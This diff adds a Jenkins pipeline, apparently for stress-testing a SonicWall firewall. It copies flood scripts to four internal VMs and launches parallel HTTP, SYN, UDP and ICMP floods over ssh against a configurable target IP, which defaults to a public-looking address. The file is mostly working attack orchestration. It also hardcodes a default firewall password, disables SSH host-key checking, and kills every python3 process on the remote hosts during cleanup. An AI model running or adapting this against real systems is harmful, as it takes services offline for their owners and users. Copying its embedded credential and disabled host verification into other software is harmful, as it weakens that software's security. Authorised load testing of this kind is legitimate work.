@@ -1,0 +1,384 @@
+pipeline {
+    agent { label "DDoS-Master" }
+    
+    environment {
+        BASE_PATH = "src"
+        HTTP_ATTACK_PATH = "${BASE_PATH}/DDOS/HTTP_DDOS_Attack"
+        
+        SLAVE_IPS = '10.7.13.72,10.7.13.73,10.7.13.74,10.7.13.75'
+        VM_USERNAME = 'sonicwall'
+        REMOTE_SCRIPT_PATH = '/tmp/hping3_attack.py'
+        REMOTE_HTTP_SCRIPT_PATH = '/tmp/ddos.py'
+    }
+    
+    parameters {
+        // HTTP DDoS Attack
+        booleanParam(name: 'HTTP_DDOS_Attack', defaultValue: false, description: 'Enable HTTP DDoS Attack')
+        // hping3 attacks
+        booleanParam(name: 'SYN_Flood_Attack', defaultValue: false, description: 'Enable SYN Flood Attack')
+        booleanParam(name: 'UDP_Flood_Attack', defaultValue: false, description: 'Enable UDP Flood Attack')
+        booleanParam(name: 'ICMP_Flood_Attack', defaultValue: false, description: 'Enable ICMP Flood Attack')
+        
+        string(name: 'Target_ip', defaultValue: '138.201.0.1', description: 'Target IP address')
+        string(name: 'Target_port', defaultValue: '80', description: 'Target port')
+        string(name: 'ATTACK_DURATION', defaultValue: '60', description: 'Attack duration (seconds)')
+        
+        string(name: 'Firewall_Username', defaultValue: 'admin', description: 'Firewall username')
+        password(name: 'Firewall_Password', defaultValue: '123qwe!@#QWE', description: 'Firewall password')
+        
+        booleanParam(name: 'CLEAN_WORKSPACE', defaultValue: true, description: 'Clean workspace')
+        booleanParam(name: 'SAVE_LOGS', defaultValue: true, description: 'Save logs')
+    }
+    
+    stages {
+        stage('Parameter Validation') {
+            steps {
+                script {
+                    def targetIp = params.Target_ip
+                    def targetPort = params.Target_port
+                    
+                    def ipPattern = /^(\d{1,3}\.){3}\d{1,3}$/
+                    if (!(targetIp ==~ ipPattern)) {
+                        error("❌ Invalid IP address format: ${targetIp}")
+                    }
+                    
+                    def attacksSelected = params.HTTP_DDOS_Attack || 
+                                        params.SYN_Flood_Attack || 
+                                        params.UDP_Flood_Attack || 
+                                        params.ICMP_Flood_Attack
+                    if (!attacksSelected) {
+                        error("❌ Please select at least one attack type!")
+                    }
+                    
+                    env.TARGET_IP = targetIp
+                    env.TARGET_PORT = targetPort
+                    env.FIREWALL_USERNAME = params.Firewall_Username
+                    env.FIREWALL_PASSWORD = params.Firewall_Password
+                    
+                    echo "✅ Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                    echo "✅ Duration: ${params.ATTACK_DURATION}s"
+                    echo "✅ Selected Attacks: ${getSelectedAttacks()}"
+                }
+            }
+        }
+        
+        stage('Checkout Code') {
+            steps {
+                script {
+                    if (params.CLEAN_WORKSPACE) cleanWs()
+                }
+                dir('src') {
+                    checkout([
+                        $class: 'GitSCM',
+                        branches: [[name: '*/master']],
+                        userRemoteConfigs: [[
+                            credentialsId: 'jenkinsnode-http-read-repo',
+                            url: 'http://10.7.1.41/yhou/yhou-python-scripts.git'
+                        ]]
+                    ])
+                }
+                echo "✅ Code checkout completed"
+            }
+        }
+        
+        // Smart Copy: only copy what's needed
+        stage('Copy Scripts to Slaves') {
+            steps {
+                script {
+                    def slaveIps = SLAVE_IPS.split(',')
+                    def needHping3 = params.SYN_Flood_Attack || params.UDP_Flood_Attack || params.ICMP_Flood_Attack
+                    def needHttp = params.HTTP_DDOS_Attack
+                    
+                    if (!needHping3 && !needHttp) {
+                        echo "⚠️ No attacks selected, skipping copy"
+                        return
+                    }
+                    
+                    echo "📋 Copying scripts to ${slaveIps.size()} slaves..."
+                    echo "  - hping3 scripts: ${needHping3 ? 'YES' : 'NO'}"
+                    echo "  - HTTP scripts: ${needHttp ? 'YES' : 'NO'}"
+                    
+                    def copyTasks = [:]
+                    
+                    slaveIps.eachWithIndex { vmIp, idx ->
+                        copyTasks["Copy_${idx+1}"] = {
+                            sh """
+                                echo "Copying to Slave-${idx+1} (${vmIp})..."
+                                
+                                # Copy hping3 attack script (only if needed)
+                                if [ "${needHping3}" = "true" ]; then
+                                    echo "  - Copying hping3_attack.py..."
+                                    scp -o StrictHostKeyChecking=no \\
+                                        ${WORKSPACE}/${BASE_PATH}/hping3_attack.py \\
+                                        ${VM_USERNAME}@${vmIp}:${REMOTE_SCRIPT_PATH}
+                                fi
+                                
+                                # Copy HTTP DDoS attack script (only if needed)
+                                if [ "${needHttp}" = "true" ]; then
+                                    echo "  - Copying DDoS.py..."
+                                    scp -o StrictHostKeyChecking=no \\
+                                        ${WORKSPACE}/${HTTP_ATTACK_PATH}/ddos.py \\
+                                        ${VM_USERNAME}@${vmIp}:${REMOTE_HTTP_SCRIPT_PATH}
+                                fi
+                                
+                                echo "✅ Scripts copied to Slave-${idx+1}"
+                            """
+                        }
+                    }
+                    parallel copyTasks
+                }
+            }
+        }
+        
+        // Execute all attacks in parallel on all slaves
+        stage('Execute Distributed Attacks') {
+            steps {
+                script {
+                    def slaveIps = SLAVE_IPS.split(',')
+                    def allTasks = [:]
+                    
+                    slaveIps.eachWithIndex { vmIp, slaveIdx ->
+                        
+                        // ============================================
+                        // HTTP DDoS Attack
+                        // ============================================
+                        if (params.HTTP_DDOS_Attack) {
+                            allTasks["🌐_HTTP_Slave${slaveIdx+1}_${vmIp}"] = {
+                                sh """
+                                    echo "========================================="
+                                    echo "🌐 HTTP DDOS ATTACK - Slave-${slaveIdx+1} (${vmIp})"
+                                    echo "========================================="
+                                    echo "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                                    echo "Username: ${env.FIREWALL_USERNAME}"
+                                    echo ""
+                                    
+                                    ssh -o StrictHostKeyChecking=no ${VM_USERNAME}@${vmIp} "
+                                        python3 ${REMOTE_HTTP_SCRIPT_PATH} \\
+                                            --ip ${env.TARGET_IP} \\
+                                            --port ${env.TARGET_PORT} \\
+                                            --username ${env.FIREWALL_USERNAME} \\
+                                            --password '${env.FIREWALL_PASSWORD}' \\
+                                            --duration ${params.ATTACK_DURATION}
+                                    "
+                                    
+                                    echo "✅ HTTP DDoS completed on Slave-${slaveIdx+1}"
+                                    echo "========================================="
+                                """
+                            }
+                        }
+                        
+                        // ============================================
+                        // SYN Flood Attack
+                        // ============================================
+                        if (params.SYN_Flood_Attack) {
+                            allTasks["🔥_SYN_Slave${slaveIdx+1}_${vmIp}"] = {
+                                sh """
+                                    echo "========================================="
+                                    echo "🔥 SYN FLOOD ATTACK - Slave-${slaveIdx+1} (${vmIp})"
+                                    echo "========================================="
+                                    echo "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                                    echo ""
+                                    
+                                    ssh -o StrictHostKeyChecking=no ${VM_USERNAME}@${vmIp} "
+                                        python3 ${REMOTE_SCRIPT_PATH} \\
+                                            --target-ip ${env.TARGET_IP} \\
+                                            --target-port ${env.TARGET_PORT} \\
+                                            --duration ${params.ATTACK_DURATION} \\
+                                            --attack-type syn
+                                    "
+                                    
+                                    echo "✅ SYN Flood completed on Slave-${slaveIdx+1}"
+                                    echo "========================================="
+                                """
+                            }
+                        }
+                        
+                        // ============================================
+                        // UDP Flood Attack
+                        // ============================================
+                        if (params.UDP_Flood_Attack) {
+                            allTasks["💧_UDP_Slave${slaveIdx+1}_${vmIp}"] = {
+                                sh """
+                                    echo "========================================="
+                                    echo "💧 UDP FLOOD ATTACK - Slave-${slaveIdx+1} (${vmIp})"
+                                    echo "========================================="
+                                    echo "Target: ${env.TARGET_IP}:${env.TARGET_PORT}"
+                                    echo ""
+                                    
+                                    ssh -o StrictHostKeyChecking=no ${VM_USERNAME}@${vmIp} "
+                                        python3 ${REMOTE_SCRIPT_PATH} \\
+                                            --target-ip ${env.TARGET_IP} \\
+                                            --target-port ${env.TARGET_PORT} \\
+                                            --duration ${params.ATTACK_DURATION} \\
+                                            --attack-type udp
+                                    "
+                                    
+                                    echo "✅ UDP Flood completed on Slave-${slaveIdx+1}"
+                                    echo "========================================="
+                                """
+                            }
+                        }
+                        
+                        // ============================================
+                        // ICMP Flood Attack
+                        // ============================================
+                        if (params.ICMP_Flood_Attack) {
+                            allTasks["📡_ICMP_Slave${slaveIdx+1}_${vmIp}"] = {
+                                sh """
+                                    echo "========================================="
+                                    echo "📡 ICMP FLOOD ATTACK - Slave-${slaveIdx+1} (${vmIp})"
+                                    echo "========================================="
+                                    echo "Target: ${env.TARGET_IP}"
+                                    echo ""
+                                    
+                                    ssh -o StrictHostKeyChecking=no ${VM_USERNAME}@${vmIp} "
+                                        python3 ${REMOTE_SCRIPT_PATH} \\
+                                            --target-ip ${env.TARGET_IP} \\
+                                            --target-port ${env.TARGET_PORT} \\
+                                            --duration ${params.ATTACK_DURATION} \\
+                                            --attack-type icmp
+                                    "
+                                    
+                                    echo "✅ ICMP Flood completed on Slave-${slaveIdx+1}"
+                                    echo "========================================="
+                                """
+                            }
+                        }
+                    }
+                    
+                    echo "========================================="
+                    echo "🚀 Launching ${allTasks.size()} parallel attack tasks"
+                    echo "   - ${slaveIps.size()} slaves"
+                    echo "   - ${getSelectedAttackCount()} attack types"
+                    echo "========================================="
+                    
+                    parallel allTasks
+                }
+            }
+        }
+        
+        // Collect logs from all slaves
+        stage('Collect Logs') {
+            when {
+                expression { params.SAVE_LOGS == true }
+            }
+            steps {
+                script {
+                    def slaveIps = SLAVE_IPS.split(',')
+                    def needHping3 = params.SYN_Flood_Attack || params.UDP_Flood_Attack || params.ICMP_Flood_Attack
+                    def needHttp = params.HTTP_DDOS_Attack
+                    
+                    echo "📥 Collecting logs from ${slaveIps.size()} slaves..."
+                    
+                    slaveIps.eachWithIndex { vmIp, idx ->
+                        sh """
+                            mkdir -p ${WORKSPACE}/logs/slave-${idx+1}
+                            
+                            # Collect hping3 logs (only if needed)
+                            if [ "${needHping3}" = "true" ]; then
+                                scp -o StrictHostKeyChecking=no \\
+                                    ${VM_USERNAME}@${vmIp}:/tmp/hping3_*.log \\
+                                    ${WORKSPACE}/logs/slave-${idx+1}/ 2>/dev/null || true
+                            fi
+                            
+                            # Collect HTTP DDoS logs (only if needed)
+                            if [ "${needHttp}" = "true" ]; then
+                                scp -o StrictHostKeyChecking=no \\
+                                    ${VM_USERNAME}@${vmIp}:/tmp/ddos_*.log \\
+                                    ${WORKSPACE}/logs/slave-${idx+1}/ 2>/dev/null || true
+                            fi
+                        """
+                    }
+                    
+                    archiveArtifacts artifacts: 'logs/**/*.log', allowEmptyArchive: true
+                    echo "✅ Logs archived"
+                }
+            }
+        }
+    }
+    
+    post {
+        always {
+            script {
+                def slaveIps = SLAVE_IPS.split(',')
+                def attackCount = getSelectedAttackCount()
+                
+                echo "=" * 70
+                echo "                 DISTRIBUTED DDoS SUMMARY"
+                echo "=" * 70
+                echo "Target:          ${env.TARGET_IP}:${env.TARGET_PORT}"
+                echo "Duration:        ${params.ATTACK_DURATION}s"
+                echo ""
+                echo "Attack Configuration:"
+                echo "  Slaves:          ${slaveIps.size()} VMs"
+                echo "  Attack Types:    ${attackCount}"
+                echo "  Total Parallel Tasks: ${slaveIps.size() * attackCount}"
+                echo ""
+                echo "Selected Attacks:"
+                echo "${getSelectedAttacks()}"
+                echo "=" * 70
+            }
+        }
+        
+        cleanup {
+            script {
+                def needHping3 = params.SYN_Flood_Attack || params.UDP_Flood_Attack || params.ICMP_Flood_Attack
+                def needHttp = params.HTTP_DDOS_Attack
+                
+                if (!needHping3 && !needHttp) {
+                    echo "⚠️ No attacks were executed, skipping cleanup"
+                    return
+                }
+                
+                echo "🧹 Cleaning up processes on all slaves..."
+                
+                def slaveIps = SLAVE_IPS.split(',')
+                def cleanupTasks = [:]
+                
+                slaveIps.eachWithIndex { vmIp, idx ->
+                    cleanupTasks["Cleanup_Slave_${idx+1}"] = {
+                        sh """
+                            echo "Cleaning up Slave-${idx+1} (${vmIp})..."
+                            
+                            ssh -o StrictHostKeyChecking=no ${VM_USERNAME}@${vmIp} '
+                                if [ "${needHping3}" = "true" ]; then
+                                    echo "  - Killing hping3 processes..."
+                                    sudo pkill -9 hping3 2>/dev/null || echo "    No hping3 processes found"
+                                fi
+                                
+                                if [ "${needHttp}" = "true" ]; then
+                                    echo "  - Killing python3 processes..."
+                                    pkill -9 python3 2>/dev/null || echo "    No python3 processes found"
+                                fi
+                                
+                                echo "✅ Cleanup completed on ${vmIp}"
+                            '
+                        """
+                    }
+                }
+                
+                parallel cleanupTasks
+                echo "✅ Global cleanup completed"
+            }
+        }
+    }
+}
+
+def getSelectedAttacks() {
+    def selected = []
+    def slaveCount = SLAVE_IPS.split(',').size()
+    if (params.HTTP_DDOS_Attack) selected.add("  🌐 HTTP DDoS (all ${slaveCount} slaves)")
+    if (params.SYN_Flood_Attack) selected.add("  🔥 SYN Flood (all ${slaveCount} slaves)")
+    if (params.UDP_Flood_Attack) selected.add("  💧 UDP Flood (all ${slaveCount} slaves)")
+    if (params.ICMP_Flood_Attack) selected.add("  📡 ICMP Flood (all ${slaveCount} slaves)")
+    return selected.isEmpty() ? "  None" : selected.join("\n")
+}
+
+def getSelectedAttackCount() {
+    def count = 0
+    if (params.HTTP_DDOS_Attack) count++
+    if (params.SYN_Flood_Attack) count++
+    if (params.UDP_Flood_Attack) count++
+    if (params.ICMP_Flood_Attack) count++
+    return count
+}
